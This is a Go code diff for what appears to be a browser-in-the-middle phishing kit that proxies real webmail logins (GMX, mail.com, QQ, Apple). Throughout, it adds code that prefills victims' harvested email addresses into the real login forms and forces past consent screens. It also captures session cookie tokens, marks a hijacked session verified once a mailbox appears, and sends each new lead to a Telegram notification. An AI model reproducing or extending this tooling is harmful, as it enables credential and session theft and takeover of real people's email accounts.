@@ -9,6 +9,7 @@ import (
 	"os"
 	"path/filepath"
 	"sort"
+	"strconv"
 	"strings"
 	"time"
 
@@ -116,12 +117,38 @@ func dynamicLooksLikeLogin(u, title, text string) bool {
 	return false
 }
 
+// dynamicHomeLikePage identifies provider marketing/home/consent pages whose
+// copy mentions mailboxes/inboxes without the visitor being signed in.
+func dynamicHomeLikePage(rawURL string) bool {
+	u, err := url.Parse(strings.TrimSpace(rawURL))
+	if err != nil {
+		return false
+	}
+	host := strings.ToLower(strings.TrimSuffix(u.Hostname(), "."))
+	p := u.Path
+	if p == "" {
+		p = "/"
+	}
+	switch host {
+	case "www.mail.com", "mail.com", "www.gmx.com", "gmx.com", "mail.gmx.com":
+		if p == "/" || p == "/consentpage" || strings.HasPrefix(p, "/consentpage/") || p == "/login" {
+			return true
+		}
+	}
+	return false
+}
+
 func dynamicStateKinds(u, title, text string) (loginPage, highAuth bool) {
 	if dynamicLooksLikeLogin(u, title, text) {
 		return true, false
 	}
+	if dynamicHomeLikePage(u) {
+		return false, false
+	}
 	txt := strings.ToLower(" " + title + " " + text + " ")
-	for _, k := range []string{"inbox", "compose", "mailbox", "sign out", "log out", "logout", "signout", "收件箱", "已发送", "退出登录"} {
+	// Strong signed-in markers; a single one is enough once we are past the
+	// login/home-page guards above.
+	for _, k := range []string{"inbox", "compose", "sign out", "log out", "logout", "signout", "收件箱", "已发送", "退出登录"} {
 		if strings.Contains(txt, k) {
 			return false, true
 		}
@@ -139,9 +166,12 @@ func classifyDynamicVerification(st dynamicPageState) (string, string) {
 	if dynamicLooksLikeLogin(st.U, st.T, st.X) {
 		return "failed", "login page still shown"
 	}
+	if dynamicHomeLikePage(st.U) {
+		return "failed", "provider home page shown instead of a signed-in view"
+	}
 	txt := strings.ToLower(" " + st.T + " " + st.X + " ")
 	high := []string{
-		"inbox", "compose", "mailbox", "sign out", "log out", "logout", "signout",
+		"inbox", "compose", "sign out", "log out", "logout", "signout",
 		"收件箱", "已发送", "退出登录",
 	}
 	for _, k := range high {
@@ -178,14 +208,242 @@ func dynamicPhishletFor(providerURL, host string) *Phishlet {
 		p = "/"
 	}
 	return &Phishlet{
-		Name:              "dynamic",
-		domains:           []string{registrableDomain(host)},
-		bitmCast:          true,
+		Name:    "dynamic",
+		domains: []string{registrableDomain(host)},
+		bitmSelectors: map[string][]string{
+			"user": {"#identifierId", "#username", "#login_id", "#email", "#account_name_text_field", "#loginName", "#login-email", "input[type=email]", "input[autocomplete=username]", "input[autocomplete=email]", "input[name=username]", "input[name=email]", "input[name=login]", "input[name=account]", "input[name=LOGIN_ID]", "input[name=qq]", "input[id=username]", "input[id=email]", "input[id=login_id]", "input[id=login-email]"},
+			"pass": {"input[type=password]"},
+		},
 		bitmCookieURLs:    []string{providerURL},
 		bitmCookieDomains: []string{registrableDomain(host)},
 		bitmDoneURL:       providerURL,
 		login:             LoginUrl{domain: host, path: p},
 	}
+}
+
+// maybeRetryAppleWidget reloads the Apple sign-in page when its auth iframe
+// transiently lands on Apple's commerce server-error page ("Try again later").
+func (b *BitmSession) maybeRetryAppleWidget() {
+	if b == nil || !b.dynamic || b.restored || b.dynamicPrefill || b.providerHost != "account.apple.com" {
+		return
+	}
+	if b.appleRetries >= 3 {
+		return
+	}
+	if !b.appleRetryAt.IsZero() && time.Since(b.appleRetryAt) < 4*time.Second {
+		return
+	}
+	if !b.created.IsZero() && time.Since(b.created) > 35*time.Second {
+		return
+	}
+	raw, err := b.request("Page.getFrameTree", nil, 2*time.Second)
+	if err != nil || !strings.Contains(string(raw), "/commerce/server-error") {
+		return
+	}
+	b.appleRetries++
+	b.appleRetryAt = time.Now()
+	log.Debug("bitm: apple widget server-error, reload attempt %d", b.appleRetries)
+	b.call("Page.reload", map[string]any{"ignoreCache": true})
+}
+
+// prepareDynamicProvider applies provider-specific setup before the provider
+// page is opened. GMX/mail.com hide the page behind a consent screen when no
+// consent cookie exists; their own consent bypass cookie opens the real page.
+func (b *BitmSession) prepareDynamicProvider() {
+	if b == nil || !b.dynamic || b.providerHost == "" {
+		return
+	}
+	base := registrableDomain(b.providerHost)
+	if base != "gmx.com" && base != "mail.com" {
+		return
+	}
+	cookies := []map[string]any{
+		{"name": "euconsent-bypass", "value": "1", "domain": "." + base, "path": "/", "secure": true},
+		{"name": "consentLevel", "value": "3", "domain": "." + base, "path": "/", "secure": true},
+	}
+	if _, err := b.request("Network.setCookies", map[string]any{"cookies": cookies}, 4*time.Second); err != nil {
+		log.Debug("bitm: consent bypass cookies: %v", err)
+	}
+}
+
+// dynamicClickText clicks the first visible clickable element in the remote
+// page whose text matches re (JS regex literal). Used to reveal the real
+// account/password form on provider homepages (QQ account tab, GMX/mail.com
+// login modal) before auto-filling the email.
+func (b *BitmSession) dynamicClickText(reLiteral string) bool {
+	expr := `(function(){
+		var re=` + reLiteral + `;
+		var els=document.querySelectorAll('a,button,[role=button],input[type=submit],input[type=button],span,div,li');
+		for(var i=0;i<els.length;i++){
+			var e=els[i], r=e.getBoundingClientRect(), s=getComputedStyle(e);
+			if(r.width<6||r.height<6||r.bottom<=0||r.right<=0||s.visibility==='hidden'||s.display==='none')continue;
+			var t=((e.innerText||e.value||e.getAttribute('aria-label')||e.title||'')+'').replace(/\s+/g,' ').trim();
+			if(!t||t.length>60||!re.test(t))continue;
+			// prefer the smallest matching element (link/button over wrapper)
+			var small=e;
+			var kids=e.querySelectorAll('a,button,[role=button],span');
+			for(var k=0;k<kids.length;k++){
+				var kr=kids[k].getBoundingClientRect(),kt=((kids[k].innerText||kids[k].getAttribute('aria-label')||'')+'').replace(/\s+/g,' ').trim();
+				if(kr.width>0&&kr.height>0&&kt&&kt.length<=t.length&&re.test(kt)){small=kids[k];break;}
+			}
+			try{ small.click(); }catch(err){ return "0"; }
+			return "1";
+		}
+		return "0";
+	})()`
+	return b.evalAcross(expr).Value == "1"
+}
+
+func (b *BitmSession) dynamicHasLoginInput() bool {
+	expr := `(function(){
+		var l=document.querySelectorAll('input');
+		for(var i=0;i<l.length;i++){
+			var e=l[i], r=e.getBoundingClientRect(), s=getComputedStyle(e);
+			if(r.width<30||r.height<12||r.bottom<=0||r.right<=0||s.visibility==='hidden'||s.display==='none')continue;
+			var tp=(e.getAttribute('type')||'text').toLowerCase();
+			if(/^(hidden|checkbox|radio|submit|button|file|image|reset|search)$/.test(tp))continue;
+			var id=(e.id||'').toLowerCase(), nm=(e.name||'').toLowerCase();
+			if(id==='header-search-input'||nm==='q')continue;
+			if(tp==='password'||tp==='email')return "1";
+			if(/login|email|username|account|qq/.test(id+' '+nm))return "1";
+		}
+		return "0";
+	})()`
+	return b.evalAcross(expr).Value == "1"
+}
+
+// maybeAssistDynamicProvider reveals the account/password form on provider
+// pages that open on a QR/landing/marketing view first.
+func (b *BitmSession) maybeAssistDynamicProvider() {
+	if b == nil || !b.dynamic || b.restored || b.assistDone || b.providerHost == "" {
+		return
+	}
+	if !b.assistAt.IsZero() && time.Since(b.assistAt) < 1500*time.Millisecond {
+		return
+	}
+	base := registrableDomain(b.providerHost)
+	switch {
+	case base == "qq.com":
+		if b.dynamicHasLoginInput() {
+			b.assistDone = true
+			return
+		}
+		// Desktop shows a QR tab first; mobile phones get an app splash.
+		if b.dynamicClickText(`/账密登录|账号登录|密码登录|Password login|Account login/i`) {
+			b.assistAt = time.Now()
+			log.Debug("bitm: dynamic account login clicked host=%s", b.providerHost)
+			return
+		}
+		if b.dynamicClickText(`/进入网页版邮箱|进入网页版|网页版邮箱/i`) {
+			b.assistAt = time.Now()
+			log.Debug("bitm: dynamic webmail link clicked host=%s", b.providerHost)
+			return
+		}
+	case base == "gmx.com" || base == "mail.com":
+		if b.dynamicHasLoginInput() {
+			b.assistDone = true
+			return
+		}
+		if b.dynamicClickText(`/^(mobile )?log ?in$|^login$/i`) {
+			b.assistAt = time.Now()
+			log.Debug("bitm: dynamic login form opened host=%s", b.providerHost)
+			return
+		}
+		// Mobile header hides Login inside the hamburger menu.
+		if b.dynamicClickText(`/open ?menu/i`) {
+			b.assistAt = time.Now()
+			log.Debug("bitm: dynamic mobile menu opened host=%s", b.providerHost)
+			return
+		}
+	}
+}
+
+// maybePrefillDynamicEmail fills the provider login's account field with the
+// lead email captured on the campaign landing page. It runs across the top
+// document and cross-origin login iframes (Apple/Zoho etc.) and stops as soon
+// as one field was filled, so later password/MFA steps are never touched.
+func (b *BitmSession) maybePrefillDynamicEmail() {
+	if b == nil || b.restored || b.dynamicPrefill {
+		return
+	}
+	email := strings.TrimSpace(b.dynamicEmail)
+	if email == "" {
+		email = strings.TrimSpace(b.prefillEmail)
+	}
+	if email == "" || !strings.Contains(email, "@") {
+		return
+	}
+	if !b.created.IsZero() && time.Since(b.created) > 45*time.Second {
+		return
+	}
+	mark := strconv.FormatInt(time.Now().UnixNano(), 10)
+	want := strings.ToLower(email)
+	expr := `(function(){
+		var want=` + strconv.Quote(want) + `;
+		var mark=` + strconv.Quote(mark) + `;
+		function vis(e){var r=e.getBoundingClientRect();if(r.width<30||r.height<12||r.bottom<=0||r.right<=0)return false;var s=getComputedStyle(e);return s.visibility!=='hidden'&&s.display!=='none'&&parseFloat(s.opacity||'1')>0.05;}
+		var l=document.querySelectorAll('input');
+		var best=null,bs=0,same=false;
+		for(var i=0;i<l.length;i++){
+			var e=l[i],tp=(e.getAttribute('type')||'text').toLowerCase();
+			if(/^(hidden|checkbox|radio|submit|button|file|image|reset|search|password|tel|number|date|time|range|color)$/.test(tp))continue;
+			if(!vis(e))continue;
+			var id=(e.id||'').toLowerCase(),nm=(e.name||'').toLowerCase();
+			var ac=(e.getAttribute('autocomplete')||'').toLowerCase();
+			var ph=(e.placeholder||'').toLowerCase(),al=(e.getAttribute('aria-label')||'').toLowerCase();
+			var txt=id+' '+nm+' '+ph+' '+al;
+			if(/search|query|captcha|otp|one-time|codeentry|totp|zip|postal/.test(txt))continue;
+			if(/phone/.test(txt)&&!/(email|username|account|identifier|loginfmt)/.test(txt))continue;
+			var sc=0;
+			if(ac.indexOf('username')>=0||ac.indexOf('email')>=0)sc+=120;
+			if(tp==='email')sc+=110;
+			if(/(username|email|login_id|loginid|login|account|identifier|loginfmt|account_name_text_field)/.test(txt))sc+=80;
+			if(tp==='text'||tp==='')sc+=25;
+			var form=e.form||(e.closest?e.closest('form'):null);
+			if(form&&form.querySelector('input[type=password]'))sc+=60;
+			if(sc<25)continue;
+			var v=(e.value||'').trim().toLowerCase();
+			if(v===want){
+				// The provider may already have prefilled the property without a
+				// value attribute; mirror that value into the snapshot.
+				if((e.getAttribute('value')||'').toLowerCase()!==v){e.setAttribute('value',e.value||want);}
+				same=true;continue;
+			}
+			if(sc>bs){bs=sc;best=e;}
+		}
+		if(same)return "same";
+		if(!best)return "0";
+		document.querySelectorAll('[data-bm-prefill]').forEach(function(x){x.removeAttribute('data-bm-prefill');});
+		best.setAttribute('data-bm-prefill',mark);
+		return "1";
+	})()`
+	hit := b.evalAcross(expr)
+	if hit.Value == "same" {
+		b.dynamicPrefill = true
+		b.snapMu.Lock()
+		b.lastSig = ""
+		b.snapMu.Unlock()
+		log.Debug("bitm: prefilled field already present host=%s", b.providerHost)
+		go b.burst()
+		return
+	}
+	if hit.Value != "1" {
+		return
+	}
+	sel := `[data-bm-prefill="` + mark + `"]`
+	if !b.setField(sel, email) {
+		return
+	}
+	b.dynamicPrefill = true
+	// Reflect the new value into the serialized snapshot so the viewer sees
+	// it immediately (DOM outerHTML serializes the attribute, not properties).
+	attr := `(function(){var e=document.querySelector(` + strconv.Quote(sel) + `);if(!e)return"0";e.setAttribute("value",` + strconv.Quote(email) + `);e.removeAttribute("data-bm-prefill");return"1"})()`
+	b.evalInFrameOrTop(hit.Frame, attr, false)
+	b.snapMu.Lock()
+	b.lastSig = ""
+	b.snapMu.Unlock()
+	log.Debug("bitm: dynamic email prefilled host=%s", b.providerHost)
+	go b.burst()
 }
 
 func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, providerURL, host, campaignToken string) (*BitmSession, error) {
@@ -250,6 +508,15 @@ func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, provid
 		"provider_host":       host,
 		"verification_status": "pending",
 		"bitm_token":          token,
+		"link_only":           "1",
+		"capture_kind":        "link",
+	}
+	if pkey, plabel := campaignProviderMetaForHost(host); plabel != "" {
+		if pkey == "" {
+			pkey = "dynamic"
+		}
+		customs["provider"] = pkey
+		customs["provider_label"] = plabel
 	}
 	if strings.TrimSpace(campaignToken) != "" {
 		customs["campaign_token"] = strings.TrimSpace(campaignToken)
@@ -276,6 +543,7 @@ func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, provid
 	}
 	p.sessions[s.Id] = s
 	p.sids[s.Id] = sid
+	go p.sendTelegramLeadNotificationForSession(s.Id)
 
 	pl := dynamicPhishletFor(providerURL, host)
 	bs := &BitmSession{
@@ -562,14 +830,27 @@ func (b *BitmSession) pollDynamicCookies() {
 	if err := b.mgr.p.db.SetSessionCookieTokens(b.sid, s.CookieTokens); err != nil {
 		log.Error("database: %v", err)
 	}
+	loginPage, highAuth := dynamicStateKinds(st.U, st.T, st.X)
+	if loginPage || st.PW > 0 || st.Ready == "loading" || dynamicHomeLikePage(st.U) {
+		return
+	}
+	if highAuth {
+		// A real mailbox/account page is already proof of a completed sign-in.
+		// Fresh-context cookie replay can fail on providers that keep extra
+		// state in localStorage/IndexedDB, so link-only portals finish here
+		// instead of stranding the visitor on the provider page.
+		b.verifyMu.Lock()
+		best := b.verifyBest
+		b.verifyMu.Unlock()
+		if best != "verified" {
+			b.markDynamicVerified(st.U, "authenticated provider page: "+st.T)
+			return
+		}
+	}
 	b.verifyMu.Lock()
 	busy, last, tries, best := b.verifyBusy, b.lastVerify, b.verifyTries, b.verifyBest
 	b.verifyMu.Unlock()
 	if busy || tries >= 60 || best == "verified" {
-		return
-	}
-	loginPage, highAuth := dynamicStateKinds(st.U, st.T, st.X)
-	if loginPage || st.PW > 0 {
 		return
 	}
 	wait := 30 * time.Second
